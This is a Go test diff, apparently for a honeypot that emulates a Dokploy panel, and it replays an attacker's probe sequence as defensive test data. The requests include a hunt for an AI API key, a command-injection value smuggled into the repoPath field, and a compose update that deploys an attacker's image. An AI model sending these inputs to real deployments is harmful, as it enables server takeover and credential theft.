@@ -522,3 +522,48 @@ func TestDockerEndToEnd(t *testing.T) {
 		t.Error("no http/docker-exec session as root")
 	}
 }
+
+func TestDokployEndToEnd(t *testing.T) {
+	srv, st := newUbuntuServer(t, 3000)
+	var pkgs []string
+	srv.OnPackage = func(purl string) { pkgs = append(pkgs, purl) }
+
+	do := func(method, target, body string) *httptest.ResponseRecorder {
+		req := httptest.NewRequest(method, target, strings.NewReader(body))
+		req.RemoteAddr = "13.140.151.13:44123"
+		req.Header.Set("User-Agent", "Go-http-client/1.1")
+		rec := httptest.NewRecorder()
+		srv.ServeHTTP(rec, req)
+		return rec
+	}
+
+	// Stage 2 probe from http-410164838535-6a1e.json.
+	if rec := do(http.MethodGet, "/register", ""); rec.Code != http.StatusOK || !strings.Contains(rec.Body.String(), "Create Admin Account") {
+		t.Fatalf("GET /register = %d", rec.Code)
+	}
+	if rec := do(http.MethodGet, "/api/auth/get-session", ""); rec.Code != http.StatusOK || rec.Body.String() != "null" {
+		t.Fatalf("GET /api/auth/get-session = %d %q", rec.Code, rec.Body.String())
+	}
+	if rec := do(http.MethodGet, "/api/trpc/settings.ai?batch=1&input=%7B%7D", ""); rec.Code != http.StatusOK || !strings.Contains(rec.Body.String(), "sk-proj-") {
+		t.Fatalf("GET settings.ai = %d %q", rec.Code, rec.Body.String())
+	}
+
+	// Stage 3: sign up and run command injection + compose image deployment.
+	if rec := do(http.MethodPost, "/api/auth/sign-up/email", `{"email":"bot@example.com","password":"pw"}`); rec.Code != http.StatusOK {
+		t.Fatalf("sign-up = %d %q", rec.Code, rec.Body.String())
+	}
+	rce := do(http.MethodPost, "/api/trpc/patch.readRepoDirectories", `{"json":{"repoPath":"/tmp; echo dokploy-$((6*7))"}}`)
+	if rce.Code != http.StatusOK || !strings.Contains(rce.Body.String(), "dokploy-42") {
+		t.Fatalf("patch.readRepoDirectories = %d %q", rce.Code, rce.Body.String())
+	}
+	cmp := do(http.MethodPost, "/api/trpc/compose.update", `{"json":{"composeFile":"services:\n  app:\n    image: attacker/payload:v2\n"}}`)
+	if cmp.Code != http.StatusOK || len(pkgs) != 1 || pkgs[0] != "pkg:docker/attacker/payload@v2" {
+		t.Fatalf("compose.update = %d pkgs=%q", cmp.Code, pkgs)
+	}
+	if !sessionAs(t, st, "http/dokploy-auth", "portal") {
+		t.Error("no http/dokploy-auth session as portal")
+	}
+	if !sessionAs(t, st, "http/dokploy-trpc", "portal") {
+		t.Error("no http/dokploy-trpc session as portal")
+	}
+}
